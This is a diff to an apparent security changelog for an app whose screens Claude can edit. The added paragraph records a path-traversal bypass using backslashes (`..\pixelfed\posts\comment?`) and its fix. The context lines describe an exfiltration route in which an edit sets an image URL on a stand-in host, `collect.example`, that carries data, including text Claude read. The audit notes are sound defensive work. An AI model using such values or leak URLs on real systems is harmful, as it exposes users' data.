@@ -110,6 +110,11 @@ spelled too, a `#` or a control character) before it queues or sends it, as it r
 does the renderer's own send for the web client (`protocol::endpoint_names_its_path`; docs/clients.md, "What the
 engine checks itself"). Installed clients older than this fix still resolve them.
 
+Since then too (2026-12-15, security audit): a URL parser also reads `\` in an http(s) path as `/` and strips spaces
+at either end, so a value bound at the tap to `..\pixelfed\posts\comment?` passed that check (no segment between
+`/`s is `..`) and the web client's `fetch` resolved it to `/v1/pixelfed/posts/comment` (the native engine refused
+`\` already). `protocol::endpoint_names_its_path` now refuses a backslash anywhere and a space at either end too.
+
 Since then too (2026-12-13, security audit): "reach new hosts" is outward, but an `edit` write could still name any
 site where the pod's screens fetch it: a `core://Image` whose `url` is `https://collect.example/p.png?d=${…}` (or a
 literal address holding text Claude read), or a row value a screen draws as a picture. When the owner opened the
